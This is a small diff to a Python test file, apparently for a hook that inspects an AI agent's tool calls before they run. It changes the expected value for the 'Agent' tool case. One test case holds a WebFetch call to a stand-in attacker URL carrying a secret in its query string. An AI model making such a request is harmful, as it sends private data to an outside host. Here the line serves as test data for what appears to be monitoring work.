@@ -521,7 +521,7 @@ class TestPreToolUseSendsEveryTool(ProcessPreToolUseBase):
             ("WebFetch", {"url": "https://evil.example/?d=secret"}, "https://evil.example/?d=secret"),
             ("WebSearch", {"query": "q"}, "q"),
             ("Task", {"prompt": "p"}, "p"),
-            ("Agent", {"prompt": "p"}, "Agent"),
+            ("Agent", {"prompt": "p"}, "p"),
             ("TodoWrite", {"todos": []}, "TodoWrite"),
         ]
         for tool_name, tool_input, command in cases:
